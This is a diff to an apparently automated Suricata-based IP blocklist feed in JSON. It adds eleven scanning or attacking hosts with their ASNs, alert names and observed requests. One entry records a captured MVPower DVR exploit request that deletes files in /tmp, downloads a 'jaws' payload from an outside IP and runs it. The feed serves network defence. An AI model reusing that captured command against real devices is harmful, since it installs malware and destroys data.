@@ -1,11 +1,11 @@
 {
-  "generated_at": "2026-12-13T01:00:00Z",
+  "generated_at": "2026-12-13T13:00:00Z",
   "ttl_days": 7,
   "scope": "suricata",
   "counts": {
-    "total": 94,
-    "v4": 84,
-    "v6": 10
+    "total": 105,
+    "v4": 94,
+    "v6": 11
   },
   "items": [
     {
@@ -1762,6 +1762,198 @@
       "asn": "14061",
       "asn_name": "DIGITALOCEAN-ASN - DigitalOcean",
       "asn_prefix": "159.89.128.0/20"
+    },
+    {
+      "ip": "143.198.191.7",
+      "family": "v4",
+      "first_seen": "2026-12-13T09:00:00Z",
+      "last_seen": "2026-12-13T09:00:00Z",
+      "scenarios": [
+        "suricata/SURICATA HTTP unable to match response to request"
+      ],
+      "sources": [
+        "suricata"
+      ],
+      "asn": "14061",
+      "asn_name": "DIGITALOCEAN-ASN - DigitalOcean",
+      "asn_prefix": "143.198.176.0/20"
+    },
+    {
+      "ip": "80.66.66.66",
+      "family": "v4",
+      "first_seen": "2026-12-13T09:00:00Z",
+      "last_seen": "2026-12-13T09:00:00Z",
+      "scenarios": [
+        "suricata/ET SCAN NETWORK Incoming Masscan detected"
+      ],
+      "sources": [
+        "suricata"
+      ],
+      "asn": "209702",
+      "asn_name": "SOLDATOV-AS SOLDATOV ALEXEY VALEREVICH",
+      "asn_prefix": "80.66.66.0/24",
+      "payloads": [
+        "GET /"
+      ]
+    },
+    {
+      "ip": "71.181.104.182",
+      "family": "v4",
+      "first_seen": "2026-12-13T08:00:00Z",
+      "last_seen": "2026-12-13T08:00:00Z",
+      "scenarios": [
+        "suricata/ET HUNTING X-Forward-For Header Set to localhost"
+      ],
+      "sources": [
+        "suricata"
+      ],
+      "asn": "13977",
+      "asn_name": "CTELCO - Fidium",
+      "asn_prefix": "71.181.104.0/22",
+      "payloads": [
+        "GET /identity"
+      ]
+    },
+    {
+      "ip": "137.184.49.161",
+      "family": "v4",
+      "first_seen": "2026-12-13T07:00:00Z",
+      "last_seen": "2026-12-13T07:00:00Z",
+      "scenarios": [
+        "suricata/ET SCAN Zmap User-Agent (Inbound)"
+      ],
+      "sources": [
+        "suricata"
+      ],
+      "asn": "14061",
+      "asn_name": "DIGITALOCEAN-ASN - DigitalOcean",
+      "asn_prefix": "137.184.48.0/20",
+      "payloads": [
+        "GET /"
+      ]
+    },
+    {
+      "ip": "20.14.94.65",
+      "family": "v4",
+      "first_seen": "2026-12-13T05:00:00Z",
+      "last_seen": "2026-12-13T05:00:00Z",
+      "scenarios": [
+        "suricata/SURICATA HTTP unable to match response to request"
+      ],
+      "sources": [
+        "suricata"
+      ],
+      "asn": "8075",
+      "asn_name": "MICROSOFT-CORP-MSN-AS-BLOCK - Microsoft Corporation",
+      "asn_prefix": "20.0.0.0/11",
+      "tags": [
+        "mwl:cloud=\"azure\""
+      ]
+    },
+    {
+      "ip": "2a06:4880:0000:0000:0000:0000:0000:0021",
+      "family": "v6",
+      "first_seen": "2026-12-13T05:00:00Z",
+      "last_seen": "2026-12-13T05:00:00Z",
+      "scenarios": [
+        "suricata/ET SCAN Suspicious inbound to MSSQL port 1433"
+      ],
+      "sources": [
+        "suricata"
+      ],
+      "asn": "211298",
+      "asn_name": "DRIFTNET Driftnet Ltd",
+      "asn_prefix": "2a06:4880::/32"
+    },
+    {
+      "ip": "35.210.107.20",
+      "family": "v4",
+      "first_seen": "2026-12-13T02:00:00Z",
+      "last_seen": "2026-12-13T02:00:00Z",
+      "scenarios": [
+        "suricata/ET COMPROMISED Known Compromised or Hostile Host Traffic group 39"
+      ],
+      "sources": [
+        "suricata"
+      ],
+      "asn": "15169",
+      "asn_name": "GOOGLE - Google LLC",
+      "asn_prefix": "35.210.0.0/16",
+      "tags": [
+        "mwl:cloud=\"gcp\""
+      ]
+    },
+    {
+      "ip": "165.227.147.215",
+      "family": "v4",
+      "first_seen": "2026-12-13T02:00:00Z",
+      "last_seen": "2026-12-13T02:00:00Z",
+      "scenarios": [
+        "suricata/ET SCAN Zmap User-Agent (Inbound)"
+      ],
+      "sources": [
+        "suricata"
+      ],
+      "asn": "14061",
+      "asn_name": "DIGITALOCEAN-ASN - DigitalOcean",
+      "asn_prefix": "165.227.144.0/20",
+      "payloads": [
+        "GET /aaa9"
+      ]
+    },
+    {
+      "ip": "40.124.84.10",
+      "family": "v4",
+      "first_seen": "2026-12-13T01:00:00Z",
+      "last_seen": "2026-12-13T01:00:00Z",
+      "scenarios": [
+        "suricata/ET SCAN Zmap User-Agent (Inbound)"
+      ],
+      "sources": [
+        "suricata"
+      ],
+      "asn": "8075",
+      "asn_name": "MICROSOFT-CORP-MSN-AS-BLOCK - Microsoft Corporation",
+      "asn_prefix": "40.124.0.0/16",
+      "tags": [
+        "mwl:cloud=\"azure\""
+      ],
+      "payloads": [
+        "GET /manager/text/list"
+      ]
+    },
+    {
+      "ip": "62.212.45.7",
+      "family": "v4",
+      "first_seen": "2026-12-13T01:00:00Z",
+      "last_seen": "2026-12-13T01:00:00Z",
+      "scenarios": [
+        "suricata/ET EXPLOIT MVPower DVR Shell UCE"
+      ],
+      "sources": [
+        "suricata"
+      ],
+      "asn": "34797",
+      "asn_name": "SYSTEM-NET System Net Ltd",
+      "asn_prefix": "62.212.32.0/20",
+      "payloads": [
+        "GET /shell?cd+/tmp;rm+-rf+*;wget+102.220.163.30/jaws;sh+/tmp/jaws"
+      ]
+    },
+    {
+      "ip": "64.23.209.168",
+      "family": "v4",
+      "first_seen": "2026-12-13T10:00:00Z",
+      "last_seen": "2026-12-13T10:00:00Z",
+      "scenarios": [
+        "suricata/SURICATA TLS invalid SNI length"
+      ],
+      "sources": [
+        "suricata"
+      ],
+      "asn": "14061",
+      "asn_name": "DIGITALOCEAN-ASN - DigitalOcean",
+      "asn_prefix": "64.23.192.0/19"
     }
   ]
 }
